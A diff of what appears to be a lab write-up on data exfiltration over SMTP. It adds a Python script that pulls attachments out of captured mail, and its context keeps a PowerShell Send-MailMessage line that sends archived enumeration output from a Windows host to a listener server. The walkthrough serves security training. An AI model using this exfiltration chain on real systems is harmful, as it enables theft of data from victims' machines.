@@ -261,13 +261,59 @@ tar -xzvf enum_out.tar.gz -C /home/champuser/Desktop/tar_output/
 Install and start a SMTP server:
 ```
 sudo apt install python3-aiosmtpd -y
-python3 -m aiosmtpd -n -l 0.0.0.0:25
 ```
+Write (copy paste) this receiver script:
+```
+cat > /tmp/extract_smtp.py << 'EOF'
+from email import message_from_string
+import os
+import re
+
+SAVE_DIR = "/home/kali/Desktop/smtp_exfil/"
+os.makedirs(SAVE_DIR, exist_ok=True)
+
+# Read the captured SMTP output
+with open('/home/kali/Desktop/smtp_capture.txt', 'r') as f:
+    content = f.read()
+
+# Extract the email content between DATA markers
+match = re.search(r'b\'(.*?)\'', content, re.DOTALL)
+if not match:
+    # Try finding raw email content directly
+    start = content.find('Content-Type:')
+    email_content = content[start:]
+else:
+    email_content = match.group(1)
+
+msg = message_from_string(email_content)
+saved = 0
+for part in msg.walk():
+    if part.get_content_disposition() == 'attachment':
+        filename = part.get_filename()
+        data = part.get_payload(decode=True)
+        filepath = os.path.join(SAVE_DIR, filename)
+        with open(filepath, 'wb') as f:
+            f.write(data)
+        print(f"Saved: {filename} ({len(data)} bytes)")
+        saved += 1
+
+print(f"Done. Extracted {saved} attachments.")
+EOF
+```
+Then run
+```
+python3 /tmp/extract_smtp.py
+```
+
 On Windows, send the attachments using Powershell's Send-MailMessage<br>
 * You Can run as a one-liner, or you can save it as a `.ps1` file for clarity and reuseability. I did the latter and saved it as `smtp_exfil.ps1`.
 ```
 Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
+When you receive the data it will look like this<br>
+<img width="340" height="420" alt="image" src="https://github.com/user-attachments/assets/a4faa369-4181-4859-88f7-8bb8598e99ee" />
+
+
 
 ### Demo Video
 
